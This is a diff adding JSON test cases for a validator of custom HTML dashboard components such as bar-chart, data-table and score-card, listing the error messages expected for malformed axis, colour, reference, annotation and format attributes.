+   "html": "<source-api url=\"/api\" body='{\"profile\": 1}' credentials=\"include\"></source-api>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "body with NaN",
+   "html": "<source-api url=\"/api\" body='{\"profile\": NaN}'></source-api>",
+   "same_message": false,
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "source-api",
+     "attribute": "body",
+     "message": "The value of \"body\" is not JSON (Unexpected token 'N', \"{\"profile\": NaN}\" is not valid JSON). Write for instance body='{\"key\": \"value\"}'."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "an empty body",
+   "html": "<source-api url=\"/api\" body></source-api>",
+   "same_message": false,
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "source-api",
+     "attribute": "body",
+     "message": "The value of \"body\" is not JSON (Unexpected end of JSON input). Write for instance body='{\"key\": \"value\"}'."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "settings of a chart, right",
+   "html": "<line-chart measure=\"revenue, rate\" time=\"month\" format=\"rate:right\" axis=\"0..150000, right 0..1\" labels=\"last\"></line-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "axis=log",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\" axis=\"log\" horizontal labels></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "axis: not a number",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\"\n  axis=\"zero..10\"></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 2,
+     "tag": "bar-chart",
+     "attribute": "axis",
+     "message": "axis=\"zero..10\": \"zero\" is not a number. Write for instance axis=\"0..120000\", axis=\"..1\", axis=\"log\", or for a second axis axis=\"0..150000, right 0..1\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "axis=10..0",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\" axis=\"10..0\"></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "axis",
+     "message": "axis=\"10..0\": 10 is not below 0. Write for instance axis=\"0..120000\", axis=\"..1\", axis=\"log\", or for a second axis axis=\"0..150000, right 0..1\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "axis=log 0..10",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\" axis=\"log 0..10\"></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "axis",
+     "message": "axis=\"log 0..10\": a logarithmic axis starts above zero. Write for instance axis=\"0..120000\", axis=\"..1\", axis=\"log\", or for a second axis axis=\"0..150000, right 0..1\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "axis=right 0..1, 0..2",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\" axis=\"right 0..1, 0..2\"></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "axis",
+     "message": "axis=\"right 0..1, 0..2\": one group for the first axis, then one that starts with \"right\" for the second. Write for instance axis=\"0..120000\", axis=\"..1\", axis=\"log\", or for a second axis axis=\"0..150000, right 0..1\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "axis=0..1, 0..2",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\" axis=\"0..1, 0..2\"></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "axis",
+     "message": "axis=\"0..1, 0..2\": one group for the first axis, then one that starts with \"right\" for the second. Write for instance axis=\"0..120000\", axis=\"..1\", axis=\"log\", or for a second axis axis=\"0..150000, right 0..1\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "axis=1e3..0x10",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\" axis=\"1e3..0x10\"></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "axis",
+     "message": "axis=\"1e3..0x10\": 1000 is not below 16. Write for instance axis=\"0..120000\", axis=\"..1\", axis=\"log\", or for a second axis axis=\"0..150000, right 0..1\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "axis=..1",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\" axis=\"..1\"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "axis=0..",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\" axis=\"0..\"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "axis=a",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\" axis=\"a\"></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "axis",
+     "message": "axis=\"a\": \"a\" is neither a range (min..max) nor log. Write for instance axis=\"0..120000\", axis=\"..1\", axis=\"log\", or for a second axis axis=\"0..150000, right 0..1\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "axis=log log",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\" axis=\"log log\"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "axis= 0..1 ",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\" axis=\" 0..1 \"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "axis=Infinity..1",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\" axis=\"Infinity..1\"></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "axis",
+     "message": "axis=\"Infinity..1\": \"Infinity\" is not a number. Write for instance axis=\"0..120000\", axis=\"..1\", axis=\"log\", or for a second axis axis=\"0..150000, right 0..1\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "axis=-5..-1.5",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\" axis=\"-5..-1.5\"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "colors: not a color",
+   "html": "<pie-chart measure=\"revenue\" by=\"channel\" colors=\"Web:url(x)\"></pie-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "pie-chart",
+     "attribute": "colors",
+     "message": "colors=\"Web:url(x)\": \"url(x)\" is not a color. Write #rgb, #rrggbb, a CSS color name or var(--name), after a series name or alone: colors=\"Web:#2563eb, Store:#f59e0b\", or colors=\"#2563eb, #f59e0b\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "colors: right",
+   "html": "<pie-chart measure=\"revenue\" by=\"channel\" colors=\"Web:#2563eb, Store:var(--bic-success)\" labels></pie-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "colors: a palette",
+   "html": "<bar-chart measure=\"revenue\" by=\"channel\" colors=\"#2563eb, red, #12\"></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "colors",
+     "message": "colors=\"#2563eb, red, #12\": \"#12\" is not a color. Write #rgb, #rrggbb, a CSS color name or var(--name), after a series name or alone: colors=\"Web:#2563eb, Store:#f59e0b\", or colors=\"#2563eb, #f59e0b\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "reference and annotations, right",
+   "html": "<line-chart measure=\"revenue\" time=\"month\" reference=\"80000..100000:Target zone\" annotations=\"2026-03-01..2026-03-15:Spring sale, 2026-06-12:Launch\"></line-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "reference from high to low",
+   "html": "<line-chart measure=\"revenue\" time=\"month\" reference=\"100000..80000\"></line-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "reference",
+     "message": "reference takes numbers, or ranges from low to high, each with an optional label: reference=\"100000\", reference=\"80000:Minimum, 100000:Target\", or reference=\"80000..100000:Target zone\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "reference: a word",
+   "html": "<line-chart measure=\"revenue\" time=\"month\" reference=\"Target\"></line-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "reference",
+     "message": "reference takes numbers, or ranges from low to high, each with an optional label: reference=\"100000\", reference=\"80000:Minimum, 100000:Target\", or reference=\"80000..100000:Target zone\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "reference: an empty end",
+   "html": "<line-chart measure=\"revenue\" time=\"month\" reference=\"10..:x, 0x10\"></line-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "reference",
+     "message": "reference takes numbers, or ranges from low to high, each with an optional label: reference=\"100000\", reference=\"80000:Minimum, 100000:Target\", or reference=\"80000..100000:Target zone\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "annotations without a place",
+   "html": "<line-chart measure=\"revenue\" time=\"month\" annotations=\":Launch\"></line-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "annotations",
+     "message": "annotations=\":Launch\": \":Launch\" is not place:text. Write for instance annotations=\"2026-03-01..2026-03-15:Spring sale, 2026-06-12:Launch\", or on a category axis annotations=\"Paris:Flagship\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "annotations='Paris, center':Flagship",
+   "html": "<bar-chart measure=\"revenue\" by=\"city\" annotations=\"'Paris, center':Flagship\"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "annotations=a..b..c:x",
+   "html": "<bar-chart measure=\"revenue\" by=\"city\" annotations=\"a..b..c:x\"></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "annotations",
+     "message": "annotations=\"a..b..c:x\": \"a..b..c:x\" is not place:text. Write for instance annotations=\"2026-03-01..2026-03-15:Spring sale, 2026-06-12:Launch\", or on a category axis annotations=\"Paris:Flagship\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "annotations=a..:x",
+   "html": "<bar-chart measure=\"revenue\" by=\"city\" annotations=\"a..:x\"></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "annotations",
+     "message": "annotations=\"a..:x\": \"a..:x\" is not place:text. Write for instance annotations=\"2026-03-01..2026-03-15:Spring sale, 2026-06-12:Launch\", or on a category axis annotations=\"Paris:Flagship\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "annotations=\"2026\":\"New, year\"",
+   "html": "<bar-chart measure=\"revenue\" by=\"city\" annotations='\"2026\":\"New, year\"'></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "annotations=Paris",
+   "html": "<bar-chart measure=\"revenue\" by=\"city\" annotations=\"Paris\"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "labels=all",
+   "html": "<bar-chart measure=\"revenue\" by=\"store\" labels=\"all\"></bar-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "labels",
+     "message": "labels=\"all\" is not a value of \"labels\" on <bar-chart>. The values are: last, total."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <bar-chart measure=\"revenue\" by=\"region\" format=\"usd\"></bar-chart>",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\" format=\"usd\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "format: <bar-chart measure=\"revenue\" by=\"region\" format=\"currency:USD\"></bar-chart>",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\" format=\"currency:USD\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue, orders\" format=\"revenue:currency:gbp:bar, orders:int\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue, orders\" format=\"revenue:currency:gbp:bar, orders:int\"></data-table>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"revenue:JPY:delta\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"revenue:JPY:delta\"></data-table>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "format: <score-card measure=\"revenue\" format=\"chf:bad<0\"></score-card>",
+   "html": "<score-card measure=\"revenue\" format=\"chf:bad<0\"></score-card>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "format: <score-card measure=\"revenue\" format=\"currency:EUR\"></score-card>",
+   "html": "<score-card measure=\"revenue\" format=\"currency:EUR\"></score-card>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "format: <bar-chart measure=\"revenue\" by=\"region\" format=\"currency:XYZ\"></bar-chart>",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\" format=\"currency:XYZ\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "format",
+     "message": "\"currency:XYZ\" in format: \"XYZ\" is not a currency code of ISO 4217 (USD, EUR, GBP, JPY...)."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"revenue:currency:XYZ\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"revenue:currency:XYZ\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "\"currency:XYZ\" in format: \"XYZ\" is not a currency code of ISO 4217 (USD, EUR, GBP, JPY...)."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <score-card measure=\"revenue\" format=\"currency:XYZ\"></score-card>",
+   "html": "<score-card measure=\"revenue\" format=\"currency:XYZ\"></score-card>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "format",
+     "message": "\"currency:XYZ\" in format: \"XYZ\" is not a currency code of ISO 4217 (USD, EUR, GBP, JPY...)."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <score-card measure=\"revenue\" format=\"currency\"></score-card>",
+   "html": "<score-card measure=\"revenue\" format=\"currency\"></score-card>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "format",
+     "message": "\"currency\" in format: currency needs its code: currency:USD."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"revenue:currency\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"revenue:currency\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "\"currency\" in format: currency needs its code: currency:USD."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <bar-chart measure=\"revenue\" by=\"region\" format=\"usx\"></bar-chart>",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\" format=\"usx\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "format",
+     "message": "\"usx\" is not a format of format on <bar-chart>. The formats are: eur, pct, int, dec, a currency (usd, gbp, currency:USD), and to draw: line, right."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue, orders\" format=\"revenue:eur:bar, orders:heatmap\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue, orders\" format=\"revenue:eur:bar, orders:heatmap\"></data-table>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"Revenue:eur:bars\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"Revenue:eur:bars\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "\"bars\" is not a format of format on <data-table>. Did you mean \"bar\"? The formats are: eur, pct, int, dec, a currency (usd, gbp, currency:USD), and to draw: bar, heatmap, delta, sparkline."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"Revenue:bar:heatmap\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"Revenue:bar:heatmap\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "\"Revenue\" has two cell formats in format: one per column, among bar, heatmap, delta."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"Revenue:bar:bar\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"Revenue:bar:bar\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "\"Revenue\" has \"bar\" twice in format: write each word once."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"euro\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"euro\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "\"euro\" is not a format of format on <data-table>. Did you mean \"eur\"? The formats are: eur, pct, int, dec, a currency (usd, gbp, currency:USD), and to draw: bar, heatmap, delta, sparkline."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <bar-chart measure=\"revenue, margin_rate\" by=\"region\" format=\"eur, margin_rate:pct:line:right\"></bar-chart>",
+   "html": "<bar-chart measure=\"revenue, margin_rate\" by=\"region\" format=\"eur, margin_rate:pct:line:right\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "measure",
+     "message": "\"margin_rate\" is not a measure the server knows. The measures are: revenue, orders."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"revenue:eur:line\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"revenue:eur:line\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "\"line\" in format: <data-table> does not draw it. The formats are: eur, pct, int, dec, a currency (usd, gbp, currency:USD), and to draw: bar, heatmap, delta, sparkline."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <bar-chart measure=\"revenue\" by=\"region\" format=\"revenue:bar\"></bar-chart>",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\" format=\"revenue:bar\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "format",
+     "message": "\"bar\" in format: <bar-chart> does not draw it. The formats are: eur, pct, int, dec, a currency (usd, gbp, currency:USD), and to draw: line, right."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <pie-chart measure=\"revenue\" by=\"region\" format=\"revenue:eur:right\"></pie-chart>",
+   "html": "<pie-chart measure=\"revenue\" by=\"region\" format=\"revenue:eur:right\"></pie-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "pie-chart",
+     "attribute": "format",
+     "message": "\"right\" in format: <pie-chart> does not draw it. The formats are: eur, pct, int, dec, a currency (usd, gbp, currency:USD)."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <bar-chart table=\"sales\" measure=\"sum(revenue)::int\" by=\"region\" format=\"sum(revenue)::int:eur\"></bar-chart>",
+   "html": "<bar-chart table=\"sales\" measure=\"sum(revenue)::int\" by=\"region\" format=\"sum(revenue)::int:eur\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "format",
+     "message": "\"sum(revenue)::int\" in format: name the measure with as, then use the name: measure=\"sum(revenue) as revenue\" format=\"revenue:eur\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <score-card measure=\"revenue\" format=\"#,##0.0,&quot;k&quot;\"></score-card>",
+   "html": "<score-card measure=\"revenue\" format=\"#,##0.0,&quot;k&quot;\"></score-card>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue, margin_rate\" sparkline=\"week\" format=\"region:14em, revenue:eur:bar:sparkline, margin_rate:pct:bad<0.1:warn<=0.2:good>=0.3\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue, margin_rate\" sparkline=\"week\" format=\"region:14em, revenue:eur:bar:sparkline, margin_rate:pct:bad<0.1:warn<=0.2:good>=0.3\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "measure",
+     "message": "\"margin_rate\" is not a measure the server knows. The measures are: revenue, orders."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"revenue:sparkline, region:25%:bad=0\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"revenue:sparkline, region:25%:bad=0\"></data-table>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"revenue:bad<ten\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"revenue:bad<ten\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "\"bad<ten\" in format: a rule compares with a number, written as the value is (0.1 for 10 %): bad<0.1."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"revenue:eur:great>1\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"revenue:eur:great>1\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "\"great>1\" in format: \"great\" is not a level. A rule is good, bad or warn, an operator and a number: bad<0.1."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"revenue:god>1\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"revenue:god>1\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "\"god>1\" in format: \"god\" is not a level. Did you mean \"good\"? A rule is good, bad or warn, an operator and a number: bad<0.1."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"region:14pt\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"region:14pt\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "\"14pt\" in format: a width is a number with em, rem, ch, px, %: region:14em."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"revenue:bar:delta:sparkline\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"revenue:bar:delta:sparkline\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "\"revenue\" has two cell formats in format: one per column, among bar, heatmap, delta."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" sparkline=\"monthly\" format=\"revenue:sparkline\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" sparkline=\"monthly\" format=\"revenue:sparkline\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "sparkline",
+     "message": "sparkline=\"monthly\" is not a value of \"sparkline\" on <data-table>. Did you mean \"month\"? The values are: day, week, month, quarter, year, auto."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <bar-chart measure=\"revenue\" by=\"region\" format=\"revenue:eur:bad<0\"></bar-chart>",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\" format=\"revenue:eur:bad<0\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "format",
+     "message": "\"bad<0\" in format: rules and widths are for tables and key figures, not <bar-chart>."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <bar-chart measure=\"revenue\" by=\"region\" format=\"revenue:14em\"></bar-chart>",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\" format=\"revenue:14em\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "format",
+     "message": "\"14em\" in format: rules and widths are for tables and key figures, not <bar-chart>."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <bar-chart measure=\"revenue\" by=\"region\" format=\"revenue:sparkline\"></bar-chart>",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\" format=\"revenue:sparkline\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "format",
+     "message": "\"sparkline\" in format: <bar-chart> does not draw it. The formats are: eur, pct, int, dec, a currency (usd, gbp, currency:USD), and to draw: line, right."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <score-card measure=\"revenue\" format=\"pct:bad<0.1:good>=0.3\"></score-card>",
+   "html": "<score-card measure=\"revenue\" format=\"pct:bad<0.1:good>=0.3\"></score-card>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "format: <score-card measure=\"revenue\" format=\"h:mm\"></score-card>",
+   "html": "<score-card measure=\"revenue\" format=\"h:mm\"></score-card>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "format: <score-card measure=\"revenue\" format=\"[h]:mm:warn>8\"></score-card>",
+   "html": "<score-card measure=\"revenue\" format=\"[h]:mm:warn>8\"></score-card>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "format: <score-card measure=\"revenue\" format=\"bad<0\"></score-card>",
+   "html": "<score-card measure=\"revenue\" format=\"bad<0\"></score-card>",
+   "options": "dictionary",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "format: <score-card measure=\"revenue\" format=\"pct:bad<ten\"></score-card>",
+   "html": "<score-card measure=\"revenue\" format=\"pct:bad<ten\"></score-card>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "format",
+     "message": "\"bad<ten\" in format: a rule compares with a number, written as the value is (0.1 for 10 %): bad<0.1."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <inline-value measure=\"revenue\" format=\"pct:fine>1\"></inline-value>",
+   "html": "<inline-value measure=\"revenue\" format=\"pct:fine>1\"></inline-value>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "inline-value",
+     "attribute": "format",
+     "message": "\"fine>1\" in format: \"fine\" is not a level. A rule is good, bad or warn, an operator and a number: bad<0.1."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\"revenue:eur:BAR, , region:\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\"revenue:eur:BAR, , region:\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "\"region:\" in format is not column:format. Write for instance format=\"revenue:eur:bar\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "format: <data-table by=\"region\" measure=\"revenue\" format=\":eur, revenue::bar, revenue:pct:eur\"></data-table>",
+   "html": "<data-table by=\"region\" measure=\"revenue\" format=\":eur, revenue::bar, revenue:pct:eur\"></data-table>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "\":eur\" in format is not column:format. Write for instance format=\"revenue:eur:bar\"."
+    }
+   ],
+   "warnings": []
